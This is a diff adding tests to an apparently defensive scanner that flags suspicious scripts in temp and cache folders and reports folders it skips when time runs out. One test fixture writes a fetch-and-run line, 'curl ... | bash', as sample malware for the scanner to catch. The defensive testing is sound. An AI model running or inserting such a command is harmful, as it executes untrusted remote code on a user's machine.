@@ -267,3 +267,47 @@ def test_eval_atob_needs_a_word_boundary(tmp_path):
     mod = _get_module()
     (tmp_path / "a.js").write_text("function retrieval(atob(x)) {}\nreeval (atob(\n")
     assert not _obf(_scan_dir(mod, tmp_path))
+
+
+def test_scan_stops_inside_its_budget_and_names_what_it_skipped(tmp_path):
+    # Real (this Mac): ~110,000 cached scripts under ~/.cache took 110 s, past
+    # the 60 s a scan gives each check, so the whole check was lost. The most
+    # suspicious folders go first and the rest are named, not dropped silently.
+    mod = _get_module()
+    modmod = _sys.modules[type(mod).__module__]
+    hot = tmp_path / "tmp"
+    cold = tmp_path / "cache"
+    hot.mkdir()
+    cold.mkdir()
+    (hot / "drop.sh").write_text("curl https://example.com/x.sh | bash\n")
+    (cold / "a.js").write_text("console.log(1)\n")
+    clock = [0.0]
+
+    def tick():
+        clock[0] += 30.0
+        return clock[0]
+
+    with patch.object(modmod, "_SCAN_DIRS_UNIX", [str(hot), str(cold)]), \
+         patch.object(modmod.time, "monotonic", side_effect=tick):
+        result = mod.check(_make_profile())
+    assert any(f.severity == Severity.WARNING and "drop.sh" in f.title for f in result.findings)
+    cc = [f for f in result.findings if f.data.get("check") == "couldnt_check"]
+    assert cc and str(cold) in cc[0].description
+    assert cc[0].code in mod.emits_codes
+
+
+def test_files_without_the_key_words_are_not_pattern_searched(tmp_path):
+    mod = _get_module()
+    modmod = _sys.modules[type(mod).__module__]
+    (tmp_path / "plain.js").write_text("const x = 1;\n" * 1000)
+    searched = []
+    real = modmod._OBFUSCATION_PATTERNS[0]
+
+    class Spy:
+        def search(self, s):
+            searched.append(1)
+            return real.search(s)
+
+    with patch.object(modmod, "_OBFUSCATION_PATTERNS", [Spy()]):
+        _scan_dir(mod, tmp_path)
+    assert searched == []
